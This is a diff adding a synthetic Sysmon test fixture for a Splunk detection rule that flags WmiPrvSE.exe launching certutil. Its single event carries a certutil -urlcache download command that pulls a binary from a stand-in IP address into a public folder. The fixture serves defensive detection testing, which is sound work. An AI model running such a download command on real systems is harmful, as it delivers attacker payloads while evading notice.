@@ -1,0 +1,23 @@
+{
+  "synthetic": true,
+  "source": "https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_wmiprvse_susp_child_processes.yml ; https://lolbas-project.github.io/lolbas/Binaries/Certutil/",
+  "platform": "splunk",
+  "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+  "label": "malicious",
+  "variant": "WmiPrvSE starts certutil -urlcache -f download (LOLBAS Certutil download). Missed before",
+  "expect_alert": true,
+  "result": "not run by CI (no Splunk runner in this repo). Local Python stand-in of the SPL logic (/workspace/stress-work/DAC-WIN-0014/run_fixtures.py, not in repo): alert=true, matches expectation",
+  "events": [
+    {
+      "EventCode": "1",
+      "host": "synthetic-win-01",
+      "UtcTime": "2026-12-24 10:00:00.000",
+      "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+      "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "certutil.exe -urlcache -f http://192.0.2.10/p.bin C:\\Users\\Public\\p.bin",
+      "User": "LAB\\synthetic-admin"
+    }
+  ]
+}
